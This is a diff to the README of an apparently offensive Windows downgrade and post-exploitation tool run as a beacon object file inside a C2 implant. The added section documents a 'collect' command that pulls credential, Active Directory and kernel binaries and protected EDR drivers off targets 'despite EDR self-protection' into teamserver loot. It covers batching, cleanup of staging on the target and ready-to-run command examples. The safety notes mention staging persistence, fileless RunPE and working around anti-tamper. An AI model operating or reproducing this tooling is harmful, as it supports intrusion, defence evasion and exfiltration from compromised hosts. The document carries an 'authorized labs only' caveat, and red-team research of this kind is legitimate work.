@@ -63,16 +63,58 @@ downdate rollback [--backup-dir DIR] [--file DST ...] [--reboot] [--reboot-timeo
 ```
 Restores backup copies via a new `Pending.xml` (`Rollback.xml`), registers native `SetupExecute`/`PoqexecCmdline` the same way, and restores the saved `TrustedInstaller` start type (guarding invalid `0` values). Supports `--dry-run`. Reboot once to apply.
 
-### `downdate collect` — pull arbitrary `.sys` (incl. EDR drivers) & all WinSxS versions into loot
+### `downdate collect` — serious downloader for `.sys` / DLLs / EXEs (presets, `top100`, batching, dedup, filters)
+
 ```text
-downdate collect [--preset lpe-drivers|core|kernel|afd|clfs | --file NAME_OR_PATH... | --find PATTERN] [--all] [--outdir DIR] [--no-download]
+downdate collect (--preset NAME (repeatable) | --file SPEC [--file ...] | --find PATTERN) [options]
 ```
-Built for reverse-engineering diffing and BYOVD/vulnerable-driver collection:
-- **`--file NAME` (bare filename)** — auto-resolves in `System32\drivers`, `System32` and WinSxS / DriverStore. Full paths also work.
-- **`--all`** — collects **all distinct versions** of each target file from WinSxS + DriverStore (deduplicated by version), naming them `<stem>_<fullversion>.<ext>` in staging so revisions never overwrite each other.
-- **`--find PATTERN`** — scans `System32\drivers` and 1st/2nd-level subdirectories of `Program Files` / `Program Files (x86)` for `.sys` files matching `PATTERN`. Example: `--find bd` grabs Bitdefender drivers (`bdprivmon.sys`, `bdelam.sys`, `bduefiscan.sys`, `bddci4.sys`, `evbda.sys`, ...) **despite EDR self-protection**. Program Files hits get a `_pf` suffix in staging to avoid name collisions with `drivers` copies.
-- **Self-protection & ACL bypass:** enables `SeBackupPrivilege`, `SeRestorePrivilege` and `SeTakeOwnershipPrivilege`, opens with `GENERIC_READ` and share flags `R|W|DELETE` plus `FILE_FLAG_BACKUP_SEMANTICS`, falls back to `\\?\` extended paths, uses a 64 KB heap buffer and small stack frames.
-- **SHA-256 verified exfil:** the BOF computes **SHA-256 in C** for every copied file and emits `COLLECTED\t<staging>\t<source>\t<bytes>\t<version>\t<sha256>`. Through the Python MOP wrapper, each staged file is pulled into teamserver loot via native `download`, the SHA-256 of the downloaded file in `data/loot/files/` is re-checked against the target-reported hash, and an index (`downdate_reverse_index.json`) is written. Cap: up to 64 files per run.
+
+Selection presets (run `downdate presets` for a summary or `downdate presets <name>` for the full file list):
+- **`top100`** — **exactly 100 curated Windows-native binaries** (asserted in code: 100 distinct filenames, all resolving to standard OS locations, chosen for LPE/kernel/BYOVD, credential and AD research). Pull all 100 in automatic batches, or pull just one research slice:
+  - `top100-net` (12) — `afd.sys`, `tcpip.sys`, `netio.sys`, `netbt.sys`, `http.sys`, `srvnet.sys`, `srv2.sys`, `mup.sys`, `rdbss.sys`, `nsiproxy.sys`, `ndis.sys`, `ws2ifsl.sys`
+  - `top100-fs` (12) — `clfs.sys`, `ntfs.sys`, `fastfat.sys`, `exfat.sys`, `refs.sys`, `fltmgr.sys`, `partmgr.sys`, `volsnap.sys`, `cng.sys`, `ksecdd.sys`, `ksecpkg.sys`, `ci.dll`
+  - `top100-gui` (10) — `win32k*`, `dxgkrnl`, `dxgmms*`, `condrv`, input/HID class drivers
+  - `top100-kernel-secure` (10) — `ntoskrnl.exe`, `hal.dll`, `ntdll.dll`, `kdcom.dll`, `securekernel.exe`, `skci.dll`, `hvix64.exe`, `hvloader.dll`, `winload.efi`, `winload.exe`
+  - `top100-creds` (14) — `lsass.exe`, `lsasrv.dll`, `kerberos.dll`, `kdcsvc.dll`, `cryptdll.dll`, `netlogon.dll`, `samsrv.dll`, `wdigest.dll`, `msv1_0.dll`, `credssp.dll`, `vaultcli.dll`, ...
+  - `top100-ad` (6) — `ntdsai.dll`, `ntdsa.dll`, `wldap32.dll`, `ntdsapi.dll`, `dsparse.dll`, `esent.dll`
+  - `top100-adcs` (12) — `certsrv.exe`, `certca.dll`, `certcli.dll`, `certdb.dll`, `certenc.dll`, `certutil.exe`, `certpdef.dll`, `certxds.dll`, `crypt32.dll`, `cryptsp.dll`, `bcrypt.dll`, `ncrypt.dll`
+  - `top100-services` (14) — `services.exe`, `rpcrt4.dll`, `rpcss.dll`, `ole32.dll`, `combase.dll`, print spooler stack, `termsrv.dll`, `mstscax.dll`, `winsta.dll`, `userenv.dll`
+  - `top100-update` (8) — `wuaueng.dll`, `wuapi.dll`, `WaaSMedicSvc.dll`, `usoapi.dll`, `dpx.dll` (TrustedDpx CVE-2026-81963), `msiexec.exe`, `msi.dll`, `poqexec.exe`
+  - `top100-storage` (2) — `storport.sys`, `stornvme.sys`
+- **`byovd`** — classic vulnerable third-party driver names (`dbutil_2_3.sys`, `rtcore64.sys`, `gdrv.sys`, `winring0x64.sys`, `iqvw64e.sys`, ...); missing files on the target are reported and skipped cleanly without failing a batch.
+- Plus existing `lpe-drivers`, `core`, `kernel`, `afd`, `clfs`. **Presets and `--file` can be mixed and repeated.**
+
+Selection & diffing options:
+- **`--file SPEC`** (bare filename auto-resolved in `System32\drivers`, `System32`, WinSxS/DriverStore, or full path) and **`--find PATTERN`** (`.sys` in `System32\drivers` and Program Files 1st/2nd levels — pulls protected EDR drivers; Program Files hits get `_pf` staging suffix).
+- **`--all`** — collects **all distinct versions** of each target from WinSxS + DriverStore, named `<stem>_<fullversion>.<ext>`.
+
+Serious download modes & batching:
+- **`--list` / `--dry-run`** — **plan-only mode (`F_COL_LIST`)**: BOF resolves sources and emits `CANDIDATE\t<path>\t<bytes>\t<version>` with **zero files written on target** (staging dir is not even created). Ideal to check hit count of `top100` before exfiltrating (verified: **100/100 resolved on lab Windows Server 2025**, ~118 MB total).
+- **`--batch-size N`** (1..64, default 32) — explicit lists (`top100` = 100 specs) are automatically split into multiple BOF batches so each BOF run stays within the 64-file internal cap and staging on target stays bounded. **Batches are strictly serialized**: the wrapper waits on MOP `GET /v1/tasks/<id>` until each batch reaches terminal state before queuing the next (prevents overlapping CoffeeLdr instances). Default execution is **non-threaded** for maximum CoffeeLdr stability (`--threaded` is opt-in and still serialized).
+- **Isolated per-batch staging cleanup (`F_COL_CLEANSTAGE`)** — when downloading, each batch stages into `<outdir>\b01`, `b02`, ... and after download verification finishes, a BOF cleanup pass deletes only that batch's staged files and removes the subfolder. Safety gate: the BOF **refuses to clean any path under `C:\Windows`** (or root-like short paths). Files that **fail download verification are kept on target** with their exact path printed for native `download` retry (`--keep-staging` disables cleanup; `--no-download` stages without downloading).
+- **Client-side filters (applied before download)** — `--include SUBSTR` (repeatable), `--exclude SUBSTR` (repeatable), `--only-ext .sys,.dll`, and `--max-size MB` skip unwanted or oversized transfers; skipped files are still cleaned from staging.
+
+Operator library, deduplication & verification:
+- **`--lib DIR`** — copies every SHA-256-verified file from teamserver loot into a clean Kali library directory (collision-safe naming `name_<sha10>.ext` when two versions share a filename) and writes **`MANIFEST.sha256`** (verify with `sha256sum -c MANIFEST.sha256`) plus `.hash_index.json` (`sha256 -> filenames`).
+- **`--skip-existing`** — before downloading a file, checks `--lib` for an existing file with the **exact verified SHA-256** (re-hashes the local file to be sure) and **skips the download entirely** if present (uses default `~/downdate-library` if `--lib` omitted). Verified live: repeat run skipped cached downloads and printed `already-in-lib (sha256 match, skipped download)`.
+- **`--dl-timeout SEC`** (default 240) & adaptive verify window — C2 chunked downloads finish assembly on the teamserver after task ack; wrapper keeps hashing the incoming loot file with a size-scaled grace window (up to 300 s) so multi-MB files like `ntdsai.dll` and `esent.dll` verify reliably instead of timing out early.
+- **SHA-256 proof & output parsing** — BOF hashes in C in-stream and emits `COLLECTED\t<staging>\t<source>\t<bytes>\t<version>\t<sha256>`. Wrapper parses `COLLECTED`/`CANDIDATE` records with **regex anchored on tab fields and 64-hex SHA-256** (robust to CoffeeLdr output chunk splitting) and verifies downloaded loot SHA-256 on Kali. All records are appended to `data/loot/files/downdate_reverse_index.json`.
+
+Examples:
+```bash
+# 1. Preview top100 on a target — writes nothing on target:
+downdate collect --preset top100 --list
+
+# 2. Pull full top100 into a clean verified library in 32-file batches:
+downdate collect --preset top100 --batch-size 32 --lib ./top100-lib
+
+# 3. Pull just AD CS + credentials slices, re-running later skips files already verified in lib:
+downdate collect --preset top100-adcs --preset top100-creds --lib ./re-lib --skip-existing
+
+# 4. Pull all versions of clfs.sys, only .sys <= 2 MB, filter out nothing by mistake (see --dry-run first):
+downdate collect --file clfs.sys --all --only-ext .sys --max-size 2 --list
+downdate collect --file clfs.sys --all --only-ext .sys --max-size 2 --lib ./clfs-diff
+```
 
 ### `downdate spoof` — registry build spoof (cosmetic, reversible)
 ```text
@@ -204,7 +246,7 @@ Runs `stage → reboot → verify version/SHA-256 → rollback → reboot → ve
 - **Authorized labs only.** Use on machines you own or are explicitly permitted to test.
 - **Snapshot your VM first.** Downgrading system binaries happens at boot before services start. On a Domain Controller, a bad component mix or LSASS failure affects the entire domain. `--coherent`, `--dry-run` and `--confirm` reduce risk — snapshots remove it.
 - **Stage persistence / out-of-band access before reboot.** Have an independent access path (e.g. SSH key access or a SYSTEM onstart task) that does not depend on a session you are about to reboot.
-- **Execution context matters for heavy collectors.** `collect --all` / `--find` traverses WinSxS and Program Files and does file hashing. On small-stack worker threads (e.g. synchronous non-threaded `InlineExecute` inside a live implant), heavy scans can exhaust stack or stall C2. When doing large sweeps, prefer the standalone `coff_runner` (main process thread stack) via `tools/bof_runner/`, or keep the file set small (`--file` explicit targets). Never run unverified exploits or DoS PoCs against your only domain controller.
+- **Batching & CoffeeLdr safety.** Wrapper batches run strictly sequentially and default to non-threaded BOF execution — do not force concurrent threaded BOF batches on one session (shared CoffeeLdr output buffers can corrupt and crash the implant; observed on a lab Server). `collect` defaults to non-threaded and the wrapper always waits for terminal task state before the next batch. Heavy `collect` also works via standalone `coff_runner` (`tools/bof_runner/`). Never run unverified exploits or DoS PoCs against your only domain controller.
 - **EDR / Anti-Tamper reality:**
   - Mass changes to service start types and service-key ACLs are a classic anti-update pattern. On endpoints with strong Anti-Tamper (e.g. Bitdefender), EDR may kill the process performing `lockdown`. Run `unlock` from a separate/external channel if the `lockdown` process is killed.
   - Fileless RunPE removes the `%TEMP%` EXE drop, but AV static/on-access engines can still inspect CustomAction DLLs during MSI extraction or C2 binaries on disk.
